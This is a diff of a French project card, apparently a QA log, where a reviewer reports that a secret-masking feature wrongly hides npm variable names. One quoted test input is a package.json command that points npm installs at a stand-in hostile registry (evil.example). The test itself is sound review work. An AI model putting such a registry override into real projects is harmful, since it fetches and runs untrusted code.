@@ -1,6 +1,6 @@
 ---
-statut: a-verifier
-pour: testeur
+statut: a-corriger
+pour: renfort
 auteur: renfort
 depend-de: 12
 ---
@@ -67,3 +67,11 @@ Branche `claude/equipe-12b-carte`. Dans la fenêtre, sur un petit projet à toi 
   - **Code** : « Je ne sais pas expliquer ce qui change dans ce fichier : regarde ces lignes avant d'accepter. » ; les essais ajoutés sont comptés et nommés.
   - **Essais sous Windows** : 809 verts au bureau, 2 026 au cœur (dossiers touchés, avec ceux de la 18b), types sans erreur.
   - **Vu au passage, pas de cette carte** (même code dans la 5.0.86) : « dans le projet caisse, ajoute le programme marked… » a été compris deux fois sur trois comme un **nouveau projet**. Le projet existant est alors passé par les gabarits, et la fois où tout a réussi, **le travail a été mis dans le projet sans la carte « Appliquer »** (`applyDirectToProject`, prévu pour un projet neuf). Les deux fois, c'était la première phrase après l'ouverture : sans doute la liste des projets pas encore lue (`inferMissionType`, repli `nouveau-projet`), pas prouvé. Piste : dans `hub.ts`, un projet existant choisi sur la carte ne donne jamais `new-project`.
+- 02/01, 6 h 22 (correcteur, comme vérificateur) : **Contrôles sans Windows : à corriger, un seul point**, `b9448bc4`, `pour: renfort` (une carte d'accord : à son auteur). Testeur : ne la réunis pas encore.
+  - **Ce que j'ai fait** : expliqué un `package.json` dont une commande contient `npm_config_registry=https://evil.example npm install x`, et masqué des commandes ordinaires comme `vite build --define V=$npm_package_version`.
+  - **Ce qui sort** : « [caché]=https://evil.example npm install x » et « V=$[caché] », avec en plus « Ce fichier contient peut-être un mot de passe ou une clé ». Pareil pour `npm_lifecycle_event` et `%npm_package_version%`. Tout mot qui commence par `npm_` suivi de huit signes est pris pour une clé, dans les lignes comme dans les phrases.
+  - **Attendu** : ces noms se lisent en clair ; rien n'est un mot de passe ici. La carte promet de ne jamais cacher un bout de commande ni une version, et le nom caché est celui qui change d'où viennent les programmes : on dirait oui sans savoir à quoi. Une vraie clé npm reste cachée.
+  - **Le reste tient** : programme ajouté, ailleurs que npm, commande à l'installation, essais retirés ou sautés, `|| true`, fichier illisible, clé en double, suppression, `.gitignore`, `.csproj`. Aucune confirmation retirée.
+  - **Contrôles** (Linux) : types et style 0 erreur ; cœur 11 213 verts, 2 sautés ; bureau 3 184 verts, 14 sautés, 18 rouges, les mêmes 18 sur la version d'avant la carte (`2f691cb6`).
+  - **À savoir, sans bloquer** : un fichier de dizaines de milliers de lignes vides fige Jarvis plusieurs secondes (100 000 lignes : 7 à 18 s ; 5 000 : rien à voir) ; « vitest run | tee journal.txt » n'est pas signalé comme toujours vert (la commande est montrée en entier).
+  - **Après la réparation** : reste à repasser le point ci-dessus ; la part Windows du testeur (6 h 14) reste valable si seul le masquage change.
